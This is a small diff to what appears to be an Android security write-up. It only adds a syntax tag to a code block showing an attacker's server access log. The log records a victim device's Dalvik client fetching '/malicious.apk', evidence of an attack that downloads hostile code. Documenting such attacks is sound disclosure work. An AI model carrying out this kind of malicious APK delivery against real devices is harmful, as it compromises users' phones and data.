@@ -74,7 +74,7 @@ startActivity(intent);
 
 ### Server-side request (attacker access log)
 
-```
+```http
 GET /malicious.apk HTTP/1.1
 User-Agent: Dalvik/2.1.0 (Linux; U; Android 10; <device model>)
 ```
